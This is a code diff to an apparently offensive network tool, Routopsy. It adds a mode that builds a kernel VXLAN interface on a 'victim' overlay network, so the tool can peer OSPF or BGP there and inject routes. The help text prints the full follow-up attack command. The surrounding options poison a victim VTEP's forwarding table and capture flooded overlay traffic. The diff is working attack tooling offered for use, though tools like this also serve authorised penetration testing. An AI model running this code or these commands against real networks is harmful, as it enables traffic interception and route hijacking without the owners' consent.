@@ -230,6 +230,62 @@ def run_vxlan_inject(interface, target, vni_spec, overlay, port, reach_ip,
                     rec['vni'], rec['eth_src'], rec['eth_dst'], rec['summary']))
 
 
+def run_vxlan_connect(interface, target, vni_spec, port, local_ip, disconnect):
+    """Self-contained kernel-VTEP plumbing for Phase 3 routing follow-through.
+
+    Creates (or with ``disconnect`` removes) a kernel VXLAN netdev joined to the
+    victim VNI, giving the host a real interface on the overlay so Routopsy's
+    normal --scan/--attack engine can peer a routing protocol over it.
+    """
+    from protocols import vxlan
+
+    try:
+        vnis = vxlan.parse_vni_range(vni_spec)
+    except ValueError as exc:
+        print(Fore.RED + Style.BRIGHT + '[-]Bad --vxlan-vni range: {}'.format(exc))
+        sys.exit(1)
+    if len(vnis) != 1:
+        print(Fore.RED + Style.BRIGHT +
+              '[-]--vxlan-connect targets one overlay: give a single --vxlan-vni '
+              '(e.g. 5000), not a range.')
+        sys.exit(1)
+    vni = vnis[0]
+    ifname = vxlan.vtep_interface_name(vni)
+
+    if disconnect:
+        print(Fore.YELLOW + Style.BRIGHT + '[-]Removing kernel VTEP {}'.format(ifname))
+        if vxlan.tear_down_vtep(ifname):
+            print(Fore.GREEN + Style.BRIGHT + '[+]Removed {}'.format(ifname))
+        else:
+            print(Fore.RED + Style.BRIGHT +
+                  '[-]Could not remove {} (already gone, or not root?).'.format(ifname))
+        return
+
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]Bringing up kernel VTEP {} -> VNI {} via {} (remote {} udp/{})'.format(
+              ifname, vni, interface, target, port))
+    try:
+        vxlan.bring_up_vtep(vni, target, interface, local_ip=local_ip, port=port,
+                            name=ifname)
+    except Exception as exc:
+        print(Fore.RED + Style.BRIGHT +
+              '[-]Failed to bring up {}: {}\n'
+              '    Needs root (run under sudo) and a bare-metal host -- kernel '
+              'VXLAN creation hangs some virtio VMs.'.format(ifname, exc))
+        sys.exit(1)
+
+    print(Fore.GREEN + Style.BRIGHT + '[+]{} is up{}'.format(
+        ifname, ' with {}'.format(local_ip) if local_ip else ''))
+    print(Fore.CYAN + Style.BRIGHT +
+          '[+]Now peer a routing protocol over the overlay, e.g.:\n'
+          '      sudo PYTHONPATH=$PWD python main.py --scan --attack '
+          '--protocol ospf --interface {} --target <overlay-neighbour> '
+          '--inject <prefix>\n'
+          '    When done, tear it down:\n'
+          '      sudo PYTHONPATH=$PWD python main.py --vxlan-connect {} '
+          '--vxlan-vni {} --vxlan-disconnect'.format(ifname, target, vni))
+
+
 def _collect_speakers(visibility):
     """Populate the report's discovered-speaker list from the scan results."""
     for p in vulnerable_ospf_packets:
@@ -626,6 +682,9 @@ if __name__== "__main__":
     parser.add_argument('--vxlan-reach', required=False, metavar='IP', help='Overlay IP to ICMP-echo through the VTEP for --vxlan-inject (defaults to the first host of --vxlan-overlay, typically the gateway/SVI).')
     parser.add_argument('--vxlan-poison', required=False, metavar='MAC', help='Poison the victim VTEP FDB for --vxlan-inject: announce this inner MAC as ours so overlay traffic for it floods to us. Use a victim host MAC, or ff:ff:ff:ff:ff:ff for broadcast/unknown-unicast.')
     parser.add_argument('--vxlan-listen', required=False, type=int, metavar='SECONDS', help='After injecting/poisoning, passively capture overlay frames flooded to us for this many seconds.')
+    parser.add_argument('--vxlan-connect', required=False, metavar='VTEP_IP', help='VXLAN routing follow-through (Phase 3): create a kernel VXLAN netdev joined to the victim VNI (remote = this VTEP), giving the host a real interface on the overlay so the normal --scan/--attack engine can peer OSPF/BGP over it. Needs --interface (underlay dev), a single --vxlan-vni, and root. Bare metal only. Pair with --vxlan-local-ip; remove with --vxlan-disconnect.')
+    parser.add_argument('--vxlan-local-ip', required=False, metavar='CIDR', help='Overlay IP to assign to the kernel VTEP for --vxlan-connect, e.g. 10.123.123.66/24.')
+    parser.add_argument('--vxlan-disconnect', required=False, action='store_true', help='Tear down the kernel VTEP created by --vxlan-connect (uses --vxlan-vni to derive the interface name).')
 
     args = parser.parse_args()
 
@@ -668,6 +727,27 @@ if __name__== "__main__":
                          args.vxlan_overlay, inject_port, args.vxlan_reach,
                          args.vxlan_poison, args.vxlan_listen,
                          float(args.scan_timeout) if args.scan_timeout else 2.0)
+        sys.exit(0)
+
+    # --vxlan-connect is the Phase 3 kernel-VTEP plumbing: create/remove a kernel
+    # VXLAN netdev so the normal engine can route over the overlay. Handle+exit.
+    if args.vxlan_connect:
+        # Teardown only needs the VNI (to derive the name); bring-up needs a dev.
+        if not args.vxlan_disconnect:
+            if not args.interface or not utility.check_if_interface_exists(args.interface):
+                print('Please provide a valid --interface (underlay device) for --vxlan-connect.')
+                sys.exit(1)
+        if args.vxlan_port:
+            try:
+                connect_port = int(str(args.vxlan_port).split(',')[0])
+            except ValueError:
+                print('--vxlan-port must be a port number.')
+                sys.exit(1)
+        else:
+            from protocols import vxlan as _vxlan
+            connect_port = _vxlan.VXLAN_DEFAULT_PORT
+        run_vxlan_connect(args.interface, args.vxlan_connect, args.vxlan_vni,
+                          connect_port, args.vxlan_local_ip, args.vxlan_disconnect)
         sys.exit(0)
 
     # --crack is a self-contained mode: it does not need the scan/attack
